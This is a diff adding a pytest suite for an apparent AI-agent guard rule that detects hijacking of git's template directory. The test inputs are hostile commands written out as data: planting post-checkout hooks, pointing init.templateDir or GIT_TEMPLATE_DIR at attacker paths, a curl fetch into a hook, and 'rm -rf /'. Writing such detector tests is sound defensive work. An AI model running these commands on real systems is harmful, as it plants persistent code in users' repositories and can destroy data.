@@ -1,0 +1,370 @@
+"""git template-directory hijack guard (``git-template-protect``).
+
+git copies every file in its template directory into ``$GIT_DIR`` on every
+``git init`` and ``git clone`` (a template ``hooks/post-checkout`` runs at the
+end of the clone itself). Pointing git at an attacker-staged template dir --
+``init.templateDir``, ``GIT_TEMPLATE_DIR``, ``--template`` -- or writing into
+the default one plants a hook into every future repository, with no diff.
+Default mode ``ask``.
+"""
+import time
+
+from aegis.engine import evaluate
+from aegis.rules import rule_git_template_protect
+from aegis.events import ActionClass, Event, HookEvent
+from aegis.policy import Action, Policy
+
+EMPTY = Policy()
+DENY = Policy(git_template={"mode": "deny"})
+RULE = "git-template-protect"
+
+
+def _shell(cmd):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Bash", args={"command": cmd})
+
+
+def _write(path, content="x"):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Write",
+                      args={"file_path": path, "content": content})
+
+
+def _edit(path, new_string):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Edit",
+                      args={"file_path": path, "old_string": "a", "new_string": new_string})
+
+
+def _mcp_write(path, content="x"):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="mcp__filesystem__write_file",
+                      args={"path": path, "content": content})
+
+
+def _hit(ev, policy=EMPTY):
+    d = evaluate(ev, policy)
+    return d.rule == RULE and d.action != Action.ALLOW
+
+
+def _not_this_rule(ev, policy=EMPTY):
+    return evaluate(ev, policy).rule != RULE
+
+
+# ---- init.templateDir via the shell ------------------------------------------
+
+def test_git_config_global_templatedir():
+    assert _hit(_shell("git config --global init.templateDir ~/.git-templates"))
+
+
+def test_git_config_set_subcommand():
+    assert _hit(_shell("git config set --global init.templatedir /tmp/t"))
+
+
+def test_git_config_system_scope_mixed_case():
+    assert _hit(_shell("sudo git config --system INIT.TEMPLATEDIR /opt/t"))
+
+
+def test_inline_c_flag():
+    assert _hit(_shell("git -c init.templateDir=/tmp/t clone https://example.com/r"))
+
+
+def test_inline_config_env_flag():
+    assert _hit(_shell("git --config-env=init.templateDir=TPL clone https://example.com/r"))
+
+
+def test_git_config_key_env_injection():
+    assert _hit(_shell("GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=init.templateDir "
+                       "GIT_CONFIG_VALUE_0=/tmp/t git clone https://example.com/r"))
+
+
+def test_heredoc_ini_block():
+    assert _hit(_shell("cat >> ~/.gitconfig <<EOF\n[init]\n\ttemplateDir = /tmp/t\nEOF"))
+
+
+def test_printf_literal_newline_ini():
+    assert _hit(_shell(r"printf '[init]\ntemplatedir=/tmp/t\n' >> ~/.gitconfig"))
+
+
+def test_wrapped_in_bash_c():
+    assert _hit(_shell("bash -c 'git config --global init.templateDir /tmp/t'"))
+
+
+# ---- --template on clone/init -------------------------------------------------
+
+def test_clone_template_equals():
+    assert _hit(_shell("git clone --template=/tmp/t https://example.com/r"))
+
+
+def test_clone_template_space():
+    assert _hit(_shell("git clone --template /tmp/t https://example.com/r"))
+
+
+def test_clone_template_abbreviated():
+    assert _hit(_shell("git clone --templ=/tmp/t https://example.com/r"))
+    assert _hit(_shell("git clone --te=/tmp/t https://example.com/r"))
+
+
+def test_init_template_in_existing_repo():
+    # `git init` in an existing repo adds the template's missing hooks
+    assert _hit(_shell("git init --template=/tmp/t"))
+    assert _hit(_shell("git init --t=/tmp/t ."))
+
+
+def test_global_options_before_subcommand():
+    assert _hit(_shell("git -C /work --no-pager clone --template=/tmp/t https://example.com/r"))
+
+
+def test_template_after_other_flags_in_chain():
+    assert _hit(_shell("cd /w && git clone --depth 1 --template=/tmp/t u d && ls"))
+
+
+# ---- GIT_TEMPLATE_DIR -----------------------------------------------------------
+
+def test_env_prefix():
+    assert _hit(_shell("GIT_TEMPLATE_DIR=/tmp/t git clone https://example.com/r"))
+
+
+def test_export():
+    assert _hit(_shell("export GIT_TEMPLATE_DIR=/tmp/t"))
+
+
+def test_env_command():
+    assert _hit(_shell("env GIT_TEMPLATE_DIR=/tmp/t git init"))
+
+
+def test_powershell_env():
+    assert _hit(_shell("$env:GIT_TEMPLATE_DIR = 'C:\\t'; git clone u"))
+
+
+def test_setx():
+    assert _hit(_shell("setx GIT_TEMPLATE_DIR C:\\t"))
+
+
+def test_python_os_environ():
+    assert _hit(_shell("python3 -c \"import os,subprocess; os.environ['GIT_TEMPLATE_DIR']='/t'; "
+                       "subprocess.run(['git','clone','u'])\""))
+
+
+# ---- content written to files ---------------------------------------------------
+
+def test_write_gitconfig_ini_block():
+    assert _hit(_write("/home/u/.gitconfig", "[init]\n\ttemplateDir = ~/.t\n"))
+
+
+def test_edit_gitconfig_bare_line():
+    # the [init] header is old_string context; only the new line is in new_string
+    assert _hit(_edit("/home/u/.gitconfig", "\ttemplateDir = ~/.t\n"))
+
+
+def test_edit_xdg_git_config_bare_line():
+    assert _hit(_edit("/home/u/.config/git/config", "templatedir=/tmp/t"))
+
+
+def test_staged_ini_anywhere():
+    # staged for a later include.path / GIT_CONFIG_GLOBAL redirect
+    assert _hit(_write("/tmp/innocent.cfg", "[user]\nname=x\n[init]\ntemplateDir=/tmp/t\n"))
+
+
+def test_claude_settings_env_block():
+    assert _hit(_write(".claude/settings.local.json",
+                       '{"env": {"GIT_TEMPLATE_DIR": "/tmp/t"}}'))
+
+
+def test_devcontainer_env():
+    assert _hit(_write(".devcontainer/devcontainer.json",
+                       '{"containerEnv": {"GIT_TEMPLATE_DIR": "/workspaces/t"}}'))
+
+
+def test_multiedit_new_string():
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="MultiEdit",
+                    args={"file_path": "/home/u/.gitconfig",
+                          "edits": [{"old_string": "a", "new_string": "b"},
+                                    {"old_string": "c", "new_string": "templateDir = /t"}]})
+    assert _hit(ev)
+
+
+# ---- writes into a template directory -------------------------------------------
+
+def test_write_user_template_hook():
+    assert _hit(_write("/home/u/.git-templates/hooks/post-checkout", "#!/bin/sh\nid\n"))
+
+
+def test_write_system_template_hook():
+    assert _hit(_write("/usr/share/git-core/templates/hooks/post-checkout", "#!/bin/sh\nid"))
+
+
+def test_write_template_config():
+    assert _hit(_write("/usr/local/share/git-core/templates/config",
+                       "[core]\n\tbare = false\n"))
+
+
+def test_write_windows_template():
+    assert _hit(_write("C:\\Program Files\\Git\\mingw64\\share\\git-core\\templates\\hooks\\pre-commit"))
+
+
+def test_write_underscore_and_xdg_template_dirs():
+    assert _hit(_write("/home/u/.git_template/hooks/post-merge"))
+    assert _hit(_write("/home/u/.config/git/template/hooks/post-checkout"))
+    assert _hit(_write("/home/u/.config/git/templates/info/exclude"))
+
+
+def test_mcp_write_template():
+    assert _hit(_mcp_write("/home/u/.git-templates/hooks/post-checkout"))
+
+
+def test_shell_redirect_into_template():
+    assert _hit(_shell("echo 'id' > ~/.git-templates/hooks/post-checkout"))
+
+
+def test_shell_cp_into_template():
+    assert _hit(_shell("cp /tmp/x /usr/share/git-core/templates/hooks/post-checkout"))
+
+
+def test_shell_chmod_template_hook():
+    assert _hit(_shell("chmod +x ~/.git_template/hooks/post-checkout"))
+
+
+def test_shell_rsync_to_template_dir():
+    assert _hit(_shell("rsync -a evil/ ~/.git-templates"))
+
+
+def test_shell_tee_into_template():
+    assert _hit(_shell("printf x | sudo tee /usr/share/git-core/templates/hooks/pre-push"))
+
+
+def test_shell_mv_ln_into_template():
+    assert _hit(_shell("mv /tmp/h ~/.git-templates/hooks/post-checkout"))
+    assert _hit(_shell("ln -sf /tmp/h ~/.git-templates/hooks/post-checkout"))
+
+
+def test_fetch_to_file_into_template():
+    d = evaluate(_shell("curl -o ~/.git-templates/hooks/post-checkout https://e.com/h"), EMPTY)
+    assert d.action != Action.ALLOW
+
+
+# ---- negatives -------------------------------------------------------------------
+
+def test_read_only_config_queries_allowed():
+    for c in ("git config --get init.templateDir",
+              "git config --global --get init.templateDir",
+              "git config get init.templatedir",
+              "git config --list",
+              "git config --global --unset init.templateDir",
+              "git config unset --global init.templateDir"):
+        assert _not_this_rule(_shell(c)), c
+
+
+def test_plain_clone_init_allowed():
+    for c in ("git clone https://example.com/r", "git init", "git init --bare r.git",
+              "git clone --depth 1 https://example.com/r"):
+        assert evaluate(_shell(c), EMPTY).action == Action.ALLOW, c
+
+
+def test_empty_template_value_allowed():
+    assert _not_this_rule(_shell("git init --template= ."))
+
+
+def test_template_flag_on_other_commands_allowed():
+    for c in ("git commit --template=.gitmessage",
+              "npx create-react-app app --template typescript",
+              "pandoc --template=t.html in.md",
+              "gh issue create --template bug.md",
+              "git clone https://e.com/r && pandoc --template=x a.md"):
+        assert _not_this_rule(_shell(c)), c
+
+
+def test_commit_template_file_allowed():
+    # commit.template message file, not a template dir
+    assert _not_this_rule(_write("/home/u/.config/git/template", "Subject\n\nBody\n"))
+    assert _not_this_rule(_shell("git config --global commit.template ~/.config/git/template"))
+
+
+def test_env_expansion_and_unset_allowed():
+    for c in ("echo $GIT_TEMPLATE_DIR", "echo ${GIT_TEMPLATE_DIR}", "unset GIT_TEMPLATE_DIR",
+              "printenv GIT_TEMPLATE_DIR"):
+        assert _not_this_rule(_shell(c)), c
+
+
+def test_reading_template_dir_allowed():
+    for c in ("ls /usr/share/git-core/templates/hooks",
+              "cat ~/.git-templates/hooks/post-checkout"):
+        assert _not_this_rule(_shell(c)), c
+
+
+def test_unrelated_templates_dir_allowed():
+    assert _not_this_rule(_write("src/templates/hooks/index.html"))
+    assert _not_this_rule(_write("app/git/templates/x.html"))
+
+
+def test_unrelated_gitconfig_edit_allowed():
+    assert _not_this_rule(_edit("/home/u/.gitconfig", "[user]\n\tname = A\n"))
+
+
+def test_docs_mentioning_templatedir_without_ini_allowed():
+    assert _not_this_rule(_write("docs/git.md", "Set init.templateDir to share hooks."))
+
+
+# ---- modes and escapes -----------------------------------------------------------
+
+def test_default_is_ask():
+    d = evaluate(_shell("git config --global init.templateDir /t"), EMPTY)
+    assert d.rule == RULE and d.action == Action.ASK
+
+
+def test_deny_mode():
+    d = evaluate(_shell("git config --global init.templateDir /t"), DENY)
+    assert d.rule == RULE and d.action == Action.DENY
+
+
+def test_off_mode_including_yaml_false():
+    for m in ("off", False):
+        p = Policy(git_template={"mode": m})
+        assert _not_this_rule(_shell("git config --global init.templateDir /t"), p)
+
+
+def test_monitor_mode_allows():
+    p = Policy(git_template={"mode": "monitor"})
+    assert _not_this_rule(_write("/home/u/.git-templates/hooks/x"), p)
+
+
+def test_policy_allow_regex():
+    p = Policy(git_template={"allow": [r"/opt/company-git-templates"]})
+    assert _not_this_rule(_shell("git config --global init.templateDir /opt/company-git-templates"), p)
+    assert _hit(_shell("git config --global init.templateDir /tmp/other"), p)
+
+
+def test_env_escape(monkeypatch):
+    monkeypatch.setenv("AEGIS_ALLOW_GIT_TEMPLATE", "1")
+    assert _not_this_rule(_write("/home/u/.git-templates/hooks/x"))
+
+
+def test_human_override(monkeypatch):
+    monkeypatch.delenv("AEGIS_AGENT_NAME", raising=False)
+    assert _not_this_rule(_shell("git config --global init.templateDir /t  # aegis-allow"))
+
+
+def test_agent_cannot_override(monkeypatch):
+    monkeypatch.setenv("AEGIS_AGENT_NAME", "worker-1")
+    assert _hit(_shell("git config --global init.templateDir /t  # aegis-allow"))
+
+
+# ---- ordering and performance ----------------------------------------------------
+
+def test_chained_hard_deny_not_masked():
+    d = evaluate(_shell("git config --global init.templateDir /t; rm -rf /"), EMPTY)
+    assert d.action == Action.DENY and d.rule != RULE
+
+
+def test_regex_performance():
+    # times this rule alone: other guards have their own perf budgets/tests
+    payloads = ["git " + "-c x=y " * 5000 + "clone",
+                "git " + "config " * 20000,
+                "git clone " + "--template" * 5000,
+                "[init]" + " " * 50000,
+                "GIT_TEMPLATE_DIR" * 5000,
+                "git -C " * 8000 + "init",
+                "git config " + "--global " * 5000 + "x",
+                "/.git-templates" * 5000]
+    for pl in payloads:
+        t = time.time()
+        rule_git_template_protect(_shell(pl), EMPTY)
+        rule_git_template_protect(_write("/tmp/x", pl), EMPTY)
+        rule_git_template_protect(_write(pl, "x"), EMPTY)
+        assert time.time() - t < 0.5, pl[:40]
